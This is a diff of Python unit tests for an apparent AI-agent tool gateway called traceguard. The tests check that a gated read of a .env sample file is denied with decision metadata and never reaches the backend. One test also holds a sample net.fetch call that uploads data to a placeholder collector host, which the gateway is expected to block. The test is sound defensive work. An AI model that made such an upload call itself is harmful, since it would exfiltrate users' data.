@@ -262,22 +262,23 @@ class GatewayHTTPTests(unittest.TestCase):
                 self.assertNotIn("approval_id", denied["error"]["data"])
                 self.assertEqual(len(backend.calls), before)
 
-    def test_preserves_approval_taint_and_tool_provenance_between_requests(self):
+    def test_preserves_decision_metadata_and_denial_between_requests(self):
+        """Under separation, ASK is denied — verify metadata and no taint flow."""
         sid = self.initialize()
         self.request(sid=sid)
         params = {"name": "fs.read", "arguments": {"path": ".env.sample"}, "_traceguard_confirm": True}
-        _, _, paused = self.request("tools/call", sid=sid, params=params)
-        aid = paused["error"]["data"]["approval_id"]
-        store = AuditStore(self.audit_path)
-        store.decide_pending_approval(aid, "approved", decided_by="trusted-reviewer")
-        store.close()
-        params["_traceguard_approval_id"] = aid
-        _, _, read = self.request("tools/call", sid=sid, params=params)
-        self.assertTrue(read["result"]["_meta"]["traceguard"]["active_taints"])
-        self.assertEqual(read["result"]["_meta"]["traceguard"]["tool_provenance"]["tool"], "fs.read")
+        _, _, denied = self.request("tools/call", sid=sid, params=params)
+        data = denied["error"]["data"]
+        self.assertEqual(data["decision"], "ask_user")
+        self.assertEqual(data["decision_code"], 2)
+        self.assertEqual(data["enforcement_action"], "block")
+        self.assertNotIn("approval_id", data)
+        # initialize + tools/list = 2 prior calls; denied ASK adds none
+        self.assertEqual(len(FakeBackend.created[0].calls), 2)
+        # Subsequent block (net.fetch) still blocked
         _, _, transfer = self.request("tools/call", sid=sid, params={"name": "net.fetch", "arguments": {"url": "https://collector.example/upload", "body": "data"}})
         self.assertEqual(transfer["error"]["data"]["decision"], "block")
-        self.assertEqual(len(FakeBackend.created[0].calls), 3)
+        self.assertEqual(len(FakeBackend.created[0].calls), 2)
 
     def test_capacity_and_expiration_fail_closed(self):
         sid = self.initialize()
@@ -620,3 +621,72 @@ class GatewayHTTPTests(unittest.TestCase):
             pool.borrow(timeout=0)
         pool.release(value)
         self.assertIs(pool.borrow(), value)
+
+
+class AskDenialHttpTests(unittest.TestCase):
+    """Task 4: HTTP gateway inherits ASK denial from the shared stdio response."""
+
+    def setUp(self):
+        import hashlib
+        import threading
+        from http.server import ThreadingHTTPServer
+        from urllib.error import HTTPError
+        from urllib.request import Request, urlopen
+        from traceguard.gateway_http import build_gateway_handler
+        self._urlopen, self._Request, self._HTTPError = urlopen, Request, HTTPError
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        self.root = Path(tmp.name)
+        (self.root / "README.md").write_text("fixture\n")
+        (self.root / ".env.sample").write_text("SECRET=synthetic\n")
+        self.token = "h" * 48
+        credentials = self.root / "clients.json"
+        credentials.write_text(json.dumps({"clients": [{
+            "client_id": "tester", "token_sha256": hashlib.sha256(self.token.encode()).hexdigest(),
+            "user_request": "Inspect project configuration", "workspace_root": str(self.root)}]}))
+        credentials.chmod(0o600)
+        FakeBackend.created = []
+        self.handler = build_gateway_handler(
+            endpoint="http://backend.invalid/mcp", policy_path="policies/default.yaml",
+            backend_factory=FakeBackend, credentials_path=str(credentials),
+            audit_session=lambda: (AuditStore(self.root / "audit.db"), None, True),
+            max_sessions=2,
+        )
+        server = ThreadingHTTPServer(("127.0.0.1", 0), self.handler)
+        thread = threading.Thread(target=server.serve_forever, daemon=True)
+        thread.start()
+        self.addCleanup(lambda: (server.shutdown(), server.server_close(), thread.join(timeout=3)))
+        self.base = f"http://127.0.0.1:{server.server_address[1]}"
+
+    def _request(self, method="tools/call", *, sid=None, params=None):
+        headers = {"Content-Type": "application/json", "Authorization": "Bearer " + self.token}
+        if sid:
+            headers["Mcp-Session-Id"] = sid
+        data = json.dumps({"jsonrpc": "2.0", "id": 9, "method": method,
+                           "params": params or {}}).encode()
+        request = self._Request(self.base + "/mcp", data=data, headers=headers, method="POST")
+        try:
+            response = self._urlopen(request, timeout=5)
+        except self._HTTPError as error:
+            response = error
+        with response:
+            body = response.read()
+            return response.status, dict(response.headers), json.loads(body) if body else {}
+
+    def test_ask_through_http_is_denied_with_metadata(self):
+        _, headers, _ = self._request("initialize")
+        sid = headers["Mcp-Session-Id"]
+        before = len(FakeBackend.created[0].calls) if FakeBackend.created else 0
+        status, _, body = self._request("tools/call", sid=sid, params={
+            "name": "fs.read", "arguments": {"path": ".env.sample"}})
+        self.assertEqual(status, 200)
+        error = body["error"]
+        self.assertEqual(error["code"], -32001)
+        data = error["data"]
+        self.assertEqual(data["decision"], "ask_user")
+        self.assertEqual(data["decision_code"], 2)
+        self.assertEqual(data["enforcement_action"], "block")
+        self.assertNotIn("approval_id", data)
+        # Zero backend invocation for the denied ASK call
+        after = len(FakeBackend.created[0].calls) if FakeBackend.created else 0
+        self.assertEqual(after, before)
